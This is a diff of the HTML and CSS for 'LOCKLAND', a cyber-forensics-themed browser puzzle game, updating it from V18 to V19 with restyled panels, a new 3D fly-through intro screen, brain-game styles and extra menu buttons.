@@ -4,120 +4,150 @@
 <meta charset="UTF-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
 <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline'; style-src 'self' 'unsafe-inline' https://fonts.googleapis.com; font-src 'self' https://fonts.gstatic.com; img-src 'self' data: blob:; connect-src 'self' https://signal-zero-api.nowjrock.workers.dev; object-src 'none'; base-uri 'self'; form-action 'self';" />
-<title>LOCKLAND // V18 Masterpiece — SOSH Cyber Forensics Command</title>
+<title>LOCKLAND // V19 4K Masterpiece — SOSH 180-Case Cyber Forensics Command</title>
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700;800&family=JetBrains+Mono:wght@500;700;800&family=Orbitron:wght@700;800;900&display=swap" rel="stylesheet">
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700;800;900&family=JetBrains+Mono:wght@500;700;800&family=Orbitron:wght@700;800;900&display=swap" rel="stylesheet">
 <style>
   :root {
-    --bg: #04070e;
-    --panel: rgba(10, 17, 31, 0.9);
-    --panel-solid: #0a111f;
+    --bg: #03060d;
+    --panel: rgba(9, 16, 30, 0.92);
+    --panel-solid: #09101e;
     --cyan: #00f0ff;
     --gold: #ffd166;
     --crimson: #ff2a5f;
     --green: #00ff9d;
     --purple: #b565ff;
     --accent: var(--cyan);
-    --glow: rgba(0, 240, 255, 0.35);
-    --text: #e8f2ff;
-    --muted: #8298ba;
-    --border: rgba(0, 240, 255, 0.26);
+    --glow: rgba(0, 240, 255, 0.4);
+    --text: #eaf3ff;
+    --muted: #849bc0;
+    --border: rgba(0, 240, 255, 0.28);
     --f-disp: 'Orbitron', system-ui, sans-serif;
     --f-ui: 'Inter', system-ui, sans-serif;
     --f-mono: 'JetBrains Mono', monospace;
   }
-  body.skin-amber     { --accent: #ffb020; --glow: rgba(255, 176, 32, 0.42); }
-  body.skin-overdrive { --accent: #00ffaa; --glow: rgba(0, 255, 170, 0.42); }
-  body.skin-crimson   { --accent: #ff2a5f; --glow: rgba(255, 42, 95, 0.45); }
-  body.skin-gold      { --accent: #facc15; --glow: rgba(250, 204, 21, 0.48); }
+  body.skin-amber     { --accent: #ffb020; --glow: rgba(255, 176, 32, 0.45); }
+  body.skin-overdrive { --accent: #00ffaa; --glow: rgba(0, 255, 170, 0.45); }
+  body.skin-crimson   { --accent: #ff2a5f; --glow: rgba(255, 42, 95, 0.48); }
+  body.skin-gold      { --accent: #facc15; --glow: rgba(250, 204, 21, 0.5); }
 
   * { box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; }
   html, body {
     width: 100%; min-height: 100%;
-    background: var(--bg);
+    background: radial-gradient(circle at 50% 0%, #0b1730 0%, #03060d 65%);
     color: var(--text);
     font-family: var(--f-ui);
     overflow-x: hidden;
   }
 
-  /* ================= DOS / MATRIX BOOT SCREEN ================= */
+  /* Subtle CRT Tactical Grid Overlay */
+  body::after {
+    content: ""; position: fixed; inset: 0; pointer-events: none; z-index: 1;
+    background: repeating-linear-gradient(to bottom, rgba(0,240,255,0.015) 0px, rgba(0,240,255,0.015) 1px, transparent 2px, transparent 4px);
+  }
+
+  /* ================= 1. DOS / MATRIX BOOT SCREEN ================= */
   #boot-screen {
     position: fixed; inset: 0; z-index: 9999;
     background: #020508;
     display: flex; flex-direction: column; justify-content: space-between;
-    padding: 28px;
-    font-family: var(--f-mono);
-    color: var(--green);
-    transition: opacity 0.65s ease, transform 0.65s ease;
+    padding: 28px; font-family: var(--f-mono); color: var(--green);
+    transition: opacity 0.5s ease;
   }
-  #boot-screen.shatter { opacity: 0; transform: scale(1.12); pointer-events: none; }
-  .boot-scanlines {
-    position: absolute; inset: 0; pointer-events: none;
-    background: repeating-linear-gradient(to bottom, rgba(0,255,157,0.04) 0px, rgba(0,255,157,0.04) 1px, transparent 2px, transparent 4px);
-  }
+  #boot-screen.fade-out { opacity: 0; pointer-events: none; }
   #boot-log {
-    position: relative; z-index: 2;
-    font-size: clamp(12px, 1.8vw, 15px);
-    line-height: 1.7; max-width: 860px; white-space: pre-wrap;
-    text-shadow: 0 0 8px rgba(0, 255, 157, 0.55);
+    position: relative; z-index: 2; font-size: clamp(12px, 1.7vw, 15px);
+    line-height: 1.72; max-width: 880px; white-space: pre-wrap;
+    text-shadow: 0 0 9px rgba(0, 255, 157, 0.55);
   }
-  .boot-warn { color: var(--crimson); text-shadow: 0 0 10px rgba(255,42,95,0.75); font-weight: 800; }
-  .boot-cyan { color: var(--cyan); text-shadow: 0 0 10px rgba(0,240,255,0.75); font-weight: 800; }
+  .boot-warn { color: var(--crimson); text-shadow: 0 0 10px rgba(255,42,95,0.8); font-weight: 800; }
+  .boot-cyan { color: var(--cyan); text-shadow: 0 0 10px rgba(0,240,255,0.8); font-weight: 800; }
   .boot-footer {
-    position: relative; z-index: 2;
-    display: flex; flex-wrap: wrap; justify-content: space-between; align-items: center; gap: 12px;
-    border-top: 1px solid rgba(0,255,157,0.25); padding-top: 14px;
+    position: relative; z-index: 2; display: flex; flex-wrap: wrap;
+    justify-content: space-between; align-items: center; gap: 12px;
+    border-top: 1px solid rgba(0,255,157,0.28); padding-top: 14px;
   }
   .boot-btn {
     background: transparent; border: 1.5px solid var(--cyan); color: var(--cyan);
     font-family: var(--f-disp); padding: 10px 20px; cursor: pointer;
     letter-spacing: 1.5px; font-weight: 800; transition: 0.2s;
   }
-  .boot-btn:hover { background: var(--cyan); color: #020508; box-shadow: 0 0 22px var(--cyan); }
+  .boot-btn:hover { background: var(--cyan); color: #020508; box-shadow: 0 0 24px var(--cyan); }
+
+  /* ================= 2. CINEMATIC 3D FLY-THROUGH VIDEO INTRO ================= */
+  #flythrough-screen {
+    position: fixed; inset: 0; z-index: 9800;
+    background: #02040a; display: none;
+    transition: opacity 0.65s ease;
+  }
+  #flythrough-screen.fade-out { opacity: 0; pointer-events: none; }
+  #flythrough-canvas { position: absolute; inset: 0; width: 100%; height: 100%; display: block; }
+  .fly-hud {
+    position: absolute; inset: 0; z-index: 4; pointer-events: none;
+    display: flex; flex-direction: column; justify-content: space-between; padding: 26px;
+  }
+  .fly-title-wrap { text-align: center; margin-top: auto; margin-bottom: auto; }
+  .fly-title {
+    font-family: var(--f-disp); font-size: clamp(32px, 7vw, 76px); font-weight: 900;
+    letter-spacing: 0.22em; color: #fff;
+    text-shadow: 0 0 28px var(--cyan), 0 0 60px rgba(0,240,255,0.55);
+  }
+  .fly-sub {
+    font-family: var(--f-mono); font-size: clamp(11px, 1.8vw, 15px);
+    color: var(--gold); letter-spacing: 0.28em; margin-top: 8px;
+  }
+  .fly-skip {
+    pointer-events: auto; align-self: flex-end;
+    background: rgba(4, 7, 14, 0.8); border: 1.5px solid var(--cyan); color: var(--cyan);
+    padding: 9px 18px; border-radius: 6px; font-family: var(--f-disp);
+    font-size: 11px; font-weight: 800; letter-spacing: 1.5px; cursor: pointer;
+  }
+  .fly-skip:hover { background: var(--cyan); color: #02040a; }
 
   /* ================= QUANTUM ZOOM PORTAL ================= */
   #quantum-portal {
     position: fixed; inset: 0; z-index: 9500; pointer-events: none; opacity: 0;
-    background: radial-gradient(circle at center, rgba(0,240,255,0.28) 0%, rgba(181,101,255,0.2) 32%, rgba(4,7,14,0.97) 72%);
+    background: radial-gradient(circle at center, rgba(0,240,255,0.3) 0%, rgba(181,101,255,0.22) 32%, rgba(3,6,13,0.97) 72%);
     display: flex; flex-direction: column; align-items: center; justify-content: center;
     transition: opacity 0.22s ease;
   }
   #quantum-portal.warping { opacity: 1; }
   .portal-ring {
-    width: 140px; height: 140px; border-radius: 50%;
-    border: 3px solid var(--cyan); border-top-color: var(--purple); border-bottom-color: var(--gold);
-    box-shadow: 0 0 40px rgba(0,240,255,0.65), inset 0 0 28px rgba(181,101,255,0.5);
-    animation: portalSpin 0.6s linear infinite;
+    width: 150px; height: 150px; border-radius: 50%;
+    border: 3.5px solid var(--cyan); border-top-color: var(--purple); border-bottom-color: var(--gold);
+    box-shadow: 0 0 44px rgba(0,240,255,0.7), inset 0 0 28px rgba(181,101,255,0.55);
+    animation: portalSpin 0.55s linear infinite;
   }
   @keyframes portalSpin {
-    0% { transform: scale(0.7) rotate(0deg); }
-    50% { transform: scale(1.15) rotate(180deg); }
-    100% { transform: scale(0.85) rotate(360deg); }
+    0% { transform: scale(0.72) rotate(0deg); }
+    50% { transform: scale(1.16) rotate(180deg); }
+    100% { transform: scale(0.84) rotate(360deg); }
   }
-  .portal-label { margin-top: 16px; font-family: var(--f-disp); font-size: 1rem; font-weight: 900; letter-spacing: 0.2em; color: #fff; text-shadow: 0 0 16px var(--cyan); }
-  .portal-sub { margin-top: 4px; font-family: var(--f-mono); font-size: 0.76rem; color: var(--gold); letter-spacing: 0.12em; }
+  .portal-label { margin-top: 16px; font-family: var(--f-disp); font-size: 1.05rem; font-weight: 900; letter-spacing: 0.22em; color: #fff; text-shadow: 0 0 18px var(--cyan); }
+  .portal-sub { margin-top: 5px; font-family: var(--f-mono); font-size: 0.78rem; color: var(--gold); letter-spacing: 0.14em; }
 
   /* ================= TOP HUD BAR ================= */
   header.topbar {
     position: sticky; top: 0; z-index: 60;
     display: flex; flex-wrap: wrap; align-items: center; justify-content: space-between;
     gap: 10px; padding: 10px 18px;
-    background: rgba(4, 7, 14, 0.94); backdrop-filter: blur(12px);
-    border-bottom: 1px solid var(--border);
+    background: rgba(3, 6, 13, 0.94); backdrop-filter: blur(14px);
+    border-bottom: 1.5px solid var(--border);
+    box-shadow: 0 4px 24px rgba(0,0,0,0.6);
   }
   .brand { display: flex; align-items: center; gap: 10px; cursor: pointer; }
   .brand-badge {
-    width: 38px; height: 38px; border-radius: 9px;
-    background: linear-gradient(135deg, var(--accent), #0055ff);
+    width: 40px; height: 40px; border-radius: 10px;
+    background: linear-gradient(135deg, var(--accent), #0044ff);
     display: grid; place-items: center; font-family: var(--f-disp);
-    font-weight: 900; color: #04070e; font-size: 18px;
-    box-shadow: 0 0 16px var(--glow);
+    font-weight: 900; color: #03060d; font-size: 20px;
+    box-shadow: 0 0 18px var(--glow);
   }
-  .brand-title { font-family: var(--f-disp); font-size: 19px; font-weight: 900; letter-spacing: 3px; line-height: 1; }
+  .brand-title { font-family: var(--f-disp); font-size: 20px; font-weight: 900; letter-spacing: 3px; line-height: 1; }
   .brand-title span { color: var(--accent); }
-  .brand-sub { font-size: 10px; letter-spacing: 1.8px; color: var(--muted); font-family: var(--f-mono); margin-top: 3px; }
-  .hud-stats { display: flex; flex-wrap: wrap; align-items: center; gap: 7px; font-family: var(--f-mono); font-size: 11.5px; }
+  .brand-sub { font-size: 9.5px; letter-spacing: 1.8px; color: var(--muted); font-family: var(--f-mono); margin-top: 3px; }
+  .hud-stats { display: flex; flex-wrap: wrap; align-items: center; gap: 6px; font-family: var(--f-mono); font-size: 11px; }
   .pill {
     padding: 5px 10px; border-radius: 6px;
     background: rgba(255,255,255,0.04); border: 1px solid rgba(255,255,255,0.12);
@@ -128,33 +158,36 @@
   .pill.green strong { color: var(--green); }
   .hud-btn {
     background: rgba(0,240,255,0.1); border: 1px solid var(--accent); color: var(--accent);
-    padding: 6px 11px; border-radius: 6px; font-family: var(--f-mono); font-size: 11px; font-weight: 800;
+    padding: 6px 10px; border-radius: 6px; font-family: var(--f-mono); font-size: 10.5px; font-weight: 800;
     cursor: pointer; transition: 0.18s;
   }
-  .hud-btn:hover { background: var(--accent); color: #04070e; }
-  .hud-btn.pro { border-color: var(--purple); color: #e9d5ff; background: linear-gradient(135deg, rgba(181,101,255,0.28), rgba(0,240,255,0.14)); }
+  .hud-btn:hover { background: var(--accent); color: #03060d; box-shadow: 0 0 14px var(--glow); }
+  .hud-btn.gold { border-color: var(--gold); color: var(--gold); background: rgba(255,209,102,0.12); }
+  .hud-btn.gold:hover { background: var(--gold); color: #03060d; }
+  .hud-btn.pro { border-color: var(--purple); color: #f3e8ff; background: linear-gradient(135deg, rgba(181,101,255,0.32), rgba(0,240,255,0.16)); }
 
   /* ================= CITY MAP VIEW ================= */
   #city-view {
-    max-width: 1220px; margin: 0 auto;
-    padding: 16px 18px 48px;
+    position: relative; z-index: 2;
+    max-width: 1280px; margin: 0 auto;
+    padding: 16px 18px 54px;
     display: flex; flex-direction: column; gap: 16px;
   }
   .midnight-bar {
     display: flex; flex-wrap: wrap; justify-content: space-between; align-items: center; gap: 8px;
-    padding: 8px 14px; border-radius: 10px;
-    background: linear-gradient(90deg, rgba(255,209,102,0.12), rgba(0,240,255,0.08));
-    border: 1px solid rgba(255,209,102,0.38);
+    padding: 9px 14px; border-radius: 10px;
+    background: linear-gradient(90deg, rgba(255,209,102,0.14), rgba(0,240,255,0.08));
+    border: 1px solid rgba(255,209,102,0.4);
     font-family: var(--f-mono); font-size: 11.5px; color: #fde68a;
   }
   .city-stage {
-    position: relative; width: 100%; height: 420px;
+    position: relative; width: 100%; height: 470px;
     border-radius: 16px; overflow: hidden;
     border: 1.5px solid var(--border);
-    background: radial-gradient(circle at 50% 20%, #0e2042 0%, #04070e 78%);
-    box-shadow: 0 0 42px rgba(0, 240, 255, 0.14);
+    background: radial-gradient(circle at 50% 18%, #10264f 0%, #040814 78%);
+    box-shadow: 0 0 50px rgba(0, 240, 255, 0.16);
   }
-  @media (max-width: 680px) { .city-stage { height: 340px; } }
+  @media (max-width: 700px) { .city-stage { height: 360px; } }
   #city-canvas { position: absolute; inset: 0; width: 100%; height: 100%; display: block; cursor: crosshair; }
   .city-overlay-header {
     position: relative; z-index: 5; padding: 14px 18px;
@@ -162,46 +195,43 @@
     gap: 10px; pointer-events: none;
   }
   .city-headline {
-    background: rgba(4, 7, 14, 0.82); border-left: 3px solid var(--accent);
-    padding: 10px 14px; border-radius: 0 8px 8px 0;
+    background: rgba(3, 6, 13, 0.84); border-left: 3.5px solid var(--accent);
+    padding: 10px 14px; border-radius: 0 8px 8px 0; backdrop-filter: blur(8px);
   }
-  .city-headline h1 { font-family: var(--f-disp); font-size: clamp(15px, 2.4vw, 21px); letter-spacing: 2px; font-weight: 900; }
+  .city-headline h1 { font-family: var(--f-disp); font-size: clamp(15px, 2.3vw, 22px); letter-spacing: 2px; font-weight: 900; }
   .city-headline p { font-size: 12px; color: var(--muted); margin-top: 3px; }
   .city-status-box {
-    background: rgba(4, 7, 14, 0.86); border: 1px solid rgba(255,42,95,0.55);
+    background: rgba(3, 6, 13, 0.88); border: 1.5px solid rgba(255,42,95,0.6);
     padding: 8px 14px; border-radius: 8px;
     font-family: var(--f-mono); font-size: 11.5px; font-weight: 800; color: var(--crimson);
   }
   .city-status-box.secured { border-color: var(--green); color: var(--green); }
   #skyline-tooltip {
-    position: absolute; z-index: 12; pointer-events: none; display: none;
-    background: rgba(4, 9, 18, 0.95); border: 1.5px solid var(--cyan);
-    padding: 8px 12px; border-radius: 8px;
+    position: absolute; z-index: 14; pointer-events: none; display: none;
+    background: rgba(3, 8, 18, 0.96); border: 1.5px solid var(--cyan);
+    padding: 9px 13px; border-radius: 8px;
     font-family: var(--f-mono); font-size: 11px; color: #fff;
-    box-shadow: 0 8px 24px rgba(0, 0, 0, 0.75);
-    transform: translate(-50%, -125%);
-    white-space: nowrap;
+    box-shadow: 0 10px 28px rgba(0,0,0,0.8);
+    transform: translate(-50%, -128%); white-space: nowrap;
   }
 
   /* District Cards Grid */
-  .districts-grid {
-    display: grid; grid-template-columns: repeat(auto-fit, minmax(310px, 1fr)); gap: 14px;
-  }
+  .districts-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(320px, 1fr)); gap: 14px; }
   .district-card {
     position: relative; background: var(--panel);
-    border: 1px solid rgba(255,42,95,0.38); border-radius: 14px; padding: 16px;
+    border: 1px solid rgba(255,42,95,0.4); border-radius: 14px; padding: 16px;
     cursor: pointer; transition: transform 0.2s, box-shadow 0.2s, border-color 0.2s; overflow: hidden;
   }
   .district-card::before {
     content: ""; position: absolute; top: 0; left: 0; right: 0; height: 3px;
     background: linear-gradient(90deg, var(--crimson), transparent);
   }
-  .district-card.cleared { border-color: rgba(0,240,255,0.55); }
+  .district-card.cleared { border-color: rgba(0,240,255,0.58); }
   .district-card.cleared::before { background: linear-gradient(90deg, var(--cyan), var(--gold)); }
-  .district-card:hover { transform: translateY(-4px); box-shadow: 0 12px 28px rgba(0,240,255,0.18); border-color: var(--accent); }
+  .district-card:hover { transform: translateY(-4px); box-shadow: 0 14px 32px rgba(0,240,255,0.2); border-color: var(--accent); }
   .d-top { display: flex; justify-content: space-between; align-items: center; margin-bottom: 8px; }
   .d-tag {
-    font-family: var(--f-mono); font-size: 10.5px; font-weight: 800; padding: 3px 8px; border-radius: 4px;
+    font-family: var(--f-mono); font-size: 10px; font-weight: 800; padding: 3px 8px; border-radius: 4px;
     background: rgba(255,42,95,0.16); color: var(--crimson); border: 1px solid rgba(255,42,95,0.45);
   }
   .district-card.cleared .d-tag { background: rgba(0,255,157,0.14); color: var(--green); border-color: rgba(0,255,157,0.45); }
@@ -210,19 +240,19 @@
   .d-meta { font-size: 12px; color: var(--muted); margin-bottom: 12px; line-height: 1.45; }
   .d-versus {
     display: flex; align-items: center; justify-content: space-between; gap: 8px;
-    padding: 8px 10px; border-radius: 9px; background: rgba(0,0,0,0.4); border: 1px solid rgba(255,255,255,0.07);
+    padding: 8px 10px; border-radius: 9px; background: rgba(0,0,0,0.45); border: 1px solid rgba(255,255,255,0.08);
     font-family: var(--f-mono); font-size: 10.5px;
   }
   .d-mini-unit { display: flex; align-items: center; gap: 7px; }
-  .d-mini-svg { width: 32px; height: 32px; border-radius: 7px; overflow: hidden; flex-shrink: 0; border: 1.5px solid var(--cyan); }
+  .d-mini-svg { width: 34px; height: 34px; border-radius: 8px; overflow: hidden; flex-shrink: 0; border: 1.5px solid var(--cyan); }
   .d-mini-svg.boss { border-color: var(--crimson); }
 
-  /* Skins & Monetization Bar */
+  /* Cast & Hub Bar */
   .hub-bar {
     display: flex; flex-wrap: wrap; justify-content: space-between; align-items: center; gap: 10px;
-    padding: 12px 16px; border-radius: 12px;
-    background: linear-gradient(120deg, rgba(181,101,255,0.14), rgba(0,240,255,0.1));
-    border: 1px solid rgba(0,240,255,0.3);
+    padding: 13px 16px; border-radius: 12px;
+    background: linear-gradient(120deg, rgba(181,101,255,0.15), rgba(0,240,255,0.1));
+    border: 1px solid rgba(0,240,255,0.32);
   }
 
   /* ================= SVG PORTRAIT MOTION ANIMATIONS ================= */
@@ -241,7 +271,7 @@
   .svg-reticle { transform-origin: 50% 50%; animation: reticleSpin 9s linear infinite; }
 
   /* ================= MISSION + COMIC VIEW ================= */
-  #mission-view { display: none; max-width: 1080px; margin: 0 auto; padding: 16px 16px 48px; }
+  #mission-view { display: none; position: relative; z-index: 2; max-width: 1100px; margin: 0 auto; padding: 16px 16px 52px; }
   .mission-nav { display: flex; flex-wrap: wrap; justify-content: space-between; align-items: center; gap: 10px; margin-bottom: 14px; }
   .back-btn {
     background: rgba(255,255,255,0.06); border: 1px solid rgba(255,255,255,0.2);
@@ -262,9 +292,8 @@
   .comic-panel.boss { border-color: var(--crimson); box-shadow: 6px 6px 0 rgba(255,42,95,0.3); }
   .comic-inner { transform: skewX(2deg); display: flex; align-items: flex-start; gap: 12px; }
   .comic-avatar {
-    width: 74px; height: 74px; flex-shrink: 0; border-radius: 12px; overflow: hidden;
-    background: #060d1c; border: 2px solid var(--cyan);
-    box-shadow: 0 0 18px rgba(0,240,255,0.35);
+    width: 78px; height: 78px; flex-shrink: 0; border-radius: 12px; overflow: hidden;
+    background: #060d1c; border: 2px solid var(--cyan); box-shadow: 0 0 18px rgba(0,240,255,0.35);
   }
   .comic-panel.boss .comic-avatar { border-color: var(--crimson); box-shadow: 0 0 18px rgba(255,42,95,0.38); }
   .comic-bubble {
@@ -283,7 +312,7 @@
   .comic-panel.boss .speaker-label { color: var(--crimson); }
 
   /* CASE DOSSIER */
-  .case-card { background: var(--panel); border: 1px solid var(--border); border-radius: 14px; padding: 18px; }
+  .case-card { background: var(--panel); border: 1.5px solid var(--border); border-radius: 14px; padding: 18px; }
   .case-header {
     display: flex; flex-wrap: wrap; justify-content: space-between; align-items: center; gap: 10px;
     margin-bottom: 10px; border-bottom: 1px solid rgba(255,255,255,0.08); padding-bottom: 10px;
@@ -293,13 +322,13 @@
   .timer-bar-wrap { width: 100%; height: 7px; border-radius: 99px; background: rgba(255,255,255,0.08); overflow: hidden; margin-bottom: 14px; }
   #timer-bar { height: 100%; width: 100%; background: linear-gradient(90deg, var(--green), var(--cyan)); transition: width 0.2s linear; }
   .artifact-box {
-    background: #03060c; border: 1px solid rgba(0,240,255,0.24); border-radius: 10px;
+    background: #02050b; border: 1px solid rgba(0,240,255,0.26); border-radius: 10px;
     padding: 14px 16px; font-family: var(--f-mono); font-size: 13px; line-height: 1.62; color: #d8e9ff;
     margin-bottom: 12px; white-space: pre-wrap;
   }
   .gold-hint-box {
     display: none; margin-bottom: 12px; padding: 12px 14px; border-radius: 10px;
-    background: linear-gradient(135deg, rgba(250,204,21,0.2), rgba(10,16,28,0.96));
+    background: linear-gradient(135deg, rgba(250,204,21,0.22), rgba(10,16,28,0.96));
     border: 1.5px solid var(--gold); color: #fff; font-size: 13px; font-weight: 700;
   }
   .gold-hint-box.show { display: block; }
@@ -331,30 +360,30 @@
   .btn-clear { background: rgba(0,255,157,0.14); border-color: var(--green); color: var(--green); }
   .btn-clear:hover { background: var(--green); color: #04100a; box-shadow: 0 0 24px rgba(0,255,157,0.5); }
   .btn-hint { background: rgba(255,209,102,0.14); border: 2px solid var(--gold); color: var(--gold); border-radius: 10px; font-family: var(--f-mono); font-size: 12px; font-weight: 800; cursor: pointer; }
-  .btn-hint:hover { background: var(--gold); color: #04070e; }
+  .btn-hint:hover { background: var(--gold); color: #03060d; }
 
   /* KINETIC COMIC SFX STAMP */
   #sfx-stamp {
     position: fixed; top: 45%; left: 50%;
-    transform: translate(-50%, -50%) scale(0.4) rotate(-8deg); z-index: 400;
+    transform: translate(-50%, -50%) scale(0.4) rotate(-8deg); z-index: 450;
     font-family: var(--f-disp); font-size: clamp(26px, 5vw, 48px); font-weight: 900; letter-spacing: 2px;
-    padding: 10px 26px; border-radius: 10px; background: var(--gold); color: #04070e;
-    border: 4px solid #04070e; box-shadow: 8px 8px 0 var(--crimson);
+    padding: 10px 26px; border-radius: 10px; background: var(--gold); color: #03060d;
+    border: 4px solid #03060d; box-shadow: 8px 8px 0 var(--crimson);
     opacity: 0; pointer-events: none; transition: all 0.24s cubic-bezier(0.18, 0.89, 0.32, 1.28);
   }
   #sfx-stamp.show { opacity: 1; transform: translate(-50%, -50%) scale(1) rotate(-5deg); }
 
   /* MODALS */
   .modal-backdrop {
-    display: none; position: fixed; inset: 0; z-index: 350;
-    background: rgba(2, 5, 12, 0.9); backdrop-filter: blur(8px);
+    display: none; position: fixed; inset: 0; z-index: 380;
+    background: rgba(2, 5, 12, 0.92); backdrop-filter: blur(10px);
     place-items: center; padding: 18px; overflow-y: auto;
   }
   .modal-card {
-    max-width: 560px; width: 100%;
-    background: linear-gradient(155deg, #0b162c, #050914);
+    max-width: 640px; width: 100%;
+    background: linear-gradient(155deg, #0b162c, #040812);
     border: 2px solid var(--accent); border-radius: 16px; padding: 22px;
-    box-shadow: 0 0 38px rgba(0,240,255,0.28);
+    box-shadow: 0 0 42px rgba(0,240,255,0.3);
   }
   .modal-card h2 { font-family: var(--f-disp); font-size: 18px; letter-spacing: 1.5px; margin-bottom: 6px; }
   .modal-stats { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin: 14px 0; font-family: var(--f-mono); }
@@ -362,22 +391,58 @@
   .m-stat span { display: block; font-size: 10.5px; color: var(--muted); }
   .m-stat strong { font-size: 19px; color: var(--accent); }
   .sz-input {
-    width: 100%; background: #04070e; border: 1px solid rgba(255,255,255,0.22);
+    width: 100%; background: #03060d; border: 1px solid rgba(255,255,255,0.22);
     color: #fff; padding: 10px 12px; border-radius: 8px; font-family: var(--f-mono); font-size: 12.5px;
   }
   .lb-table { width: 100%; border-collapse: collapse; margin-top: 10px; font-family: var(--f-mono); font-size: 12px; }
   .lb-table th, .lb-table td { padding: 8px; text-align: left; border-bottom: 1px solid rgba(255,255,255,0.08); }
+
+  /* DR. MAYA COGNITIVE MINI-GAME STYLES */
+  .maya-grid-4 { display: grid; grid-template-columns: repeat(4, 1fr); gap: 8px; margin: 14px 0; }
+  .maya-cell {
+    aspect-ratio: 1; background: rgba(0,240,255,0.08); border: 1.5px solid rgba(0,240,255,0.35);
+    border-radius: 8px; display: grid; place-items: center; font-family: var(--f-disp);
+    font-size: 20px; font-weight: 900; cursor: pointer; transition: 0.15s;
+  }
+  .maya-cell:hover { background: rgba(0,240,255,0.25); transform: scale(1.04); }
+  .maya-opts { display: grid; grid-template-columns: repeat(auto-fit, minmax(120px, 1fr)); gap: 10px; margin-top: 14px; }
+  .maya-btn {
+    padding: 12px; border-radius: 8px; background: rgba(0,240,255,0.12);
+    border: 1.5px solid var(--cyan); color: #fff; font-family: var(--f-mono);
+    font-size: 13px; font-weight: 800; cursor: pointer;
+  }
+  .maya-btn:hover { background: var(--cyan); color: #03060d; }
+  .vault-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-top: 14px; }
+  @media (max-width: 560px) { .vault-grid { grid-template-columns: 1fr; } }
+  .vault-item {
+    background: rgba(255,255,255,0.04); border: 1px solid rgba(0,240,255,0.28);
+    border-radius: 10px; padding: 14px; display: flex; flex-direction: column; gap: 8px;
+  }
 </style>
 </head>
 <body>
 
-<!-- ================= DOS / MATRIX BOOT SCREEN ================= -->
+<!-- ================= 1. DOS / MATRIX BOOT SCREEN ================= -->
 <div id="boot-screen">
-  <div class="boot-scanlines"></div>
   <div id="boot-log"></div>
   <div class="boot-footer">
-    <span style="font-size:11.5px;color:#8298ba;">SOSH // SIGNAL OVER STATIC HOLDINGS — LOCKLAND OS V18.0 MASTERPIECE</span>
-    <button class="boot-btn" onclick="finishBoot()">[ ENTER LOCKLAND &gt;&gt; ]</button>
+    <span style="font-size:11.5px;color:#849bc0;">SOSH // SIGNAL OVER STATIC HOLDINGS — LOCKLAND OS V19.0 4K MASTERPIECE</span>
+    <button class="boot-btn" onclick="startFlythrough()">[ LAUNCH 3D CITY FLY-THROUGH &gt;&gt; ]</button>
+  </div>
+</div>
+
+<!-- ================= 2. CINEMATIC 3D FLY-THROUGH VIDEO INTRO ================= -->
+<div id="flythrough-screen">
+  <canvas id="flythrough-canvas"></canvas>
+  <div class="fly-hud">
+    <div style="font-family:var(--f-mono);font-size:11.5px;color:var(--cyan);letter-spacing:2px;">
+      CAM-01 // ORBITAL DROP → LOCKLAND METROPOLIS [4K FEED]
+    </div>
+    <div class="fly-title-wrap">
+      <div class="fly-title">LOCKLAND</div>
+      <div class="fly-sub">6 DISTRICTS • 180 CASES • SOSH FORCE VS NULL SYNDICATE</div>
+    </div>
+    <button class="fly-skip" onclick="endFlythrough()">SKIP INTRO &gt;&gt;</button>
   </div>
 </div>
 
@@ -394,7 +459,7 @@
     <div class="brand-badge">L</div>
     <div>
       <div class="brand-title">LOCK<span>LAND</span></div>
-      <div class="brand-sub">SOSH FORCE // 6-DISTRICT CYBER COMMAND</div>
+      <div class="brand-sub">SOSH FORCE // 180-CASE 4K CYBER COMMAND</div>
     </div>
   </div>
   <div class="hud-stats">
@@ -402,6 +467,8 @@
     <div class="pill gold">STREAK: <strong id="hud-streak">0x</strong></div>
     <div class="pill green">LIT: <strong id="hud-cleared">0/6</strong></div>
     <button class="hud-btn" id="musicBtn" onclick="toggleMusic()">MUSIC: OFF</button>
+    <button class="hud-btn gold" onclick="openBrainLabMenu()">DR. MAYA LAB</button>
+    <button class="hud-btn" onclick="openAssetVault()">4K VAULT</button>
     <button class="hud-btn" onclick="openLeaderboardModal()">RANKS</button>
     <button class="hud-btn" onclick="openScorecard()">ID CARD</button>
     <button class="hud-btn pro" onclick="openStoreModal()">PRO PASS</button>
@@ -411,7 +478,7 @@
 <!-- ================= LIVING 6-DISTRICT CITY MAP ================= -->
 <main id="city-view">
   <div class="midnight-bar">
-    <span><strong>DAILY SHIFT RESET (12:00 AM EST):</strong> Fresh forensic packs &amp; 2 Free Vance Hints refresh nightly.</span>
+    <span><strong>DAILY SHIFT RESET (12:00 AM EST):</strong> 180 Cases Active • Dr. Maya's 8 Brain Games • 2 Free Daily Vance Hints</span>
     <span id="midnight-clock" style="font-weight:800;color:#fff;">NEXT RESET: --:--:--</span>
   </div>
 
@@ -420,8 +487,8 @@
     <div id="skyline-tooltip"></div>
     <div class="city-overlay-header">
       <div class="city-headline">
-        <h1>LOCKLAND METROPOLIS // INTERACTIVE SKYLINE</h1>
-        <p>Click any glowing skyline beacon or district card below to deploy SOSH Force.</p>
+        <h1>LOCKLAND METROPOLIS // 4K LIVE SKYLINE</h1>
+        <p>Click any glowing skyline beacon (D-01 to D-06) or district card below to deploy SOSH Force.</p>
       </div>
       <div id="city-status-box" class="city-status-box">NULL BREACH ACTIVE: 6 SECTORS AT RISK</div>
     </div>
@@ -430,16 +497,17 @@
   <section class="districts-grid" id="districts-grid"></section>
 
   <section class="hub-bar">
-    <div style="font-family:var(--f-mono);font-size:11.5px;">
+    <div style="font-family:var(--f-mono);font-size:11px;display:flex;flex-wrap:wrap;align-items:center;gap:6px;">
       <strong style="color:var(--cyan);">RIG SKINS:</strong>
-      <button class="hud-btn" style="margin-left:6px;" onclick="setSkin('default')">CYAN</button>
+      <button class="hud-btn" onclick="setSkin('default')">CYAN</button>
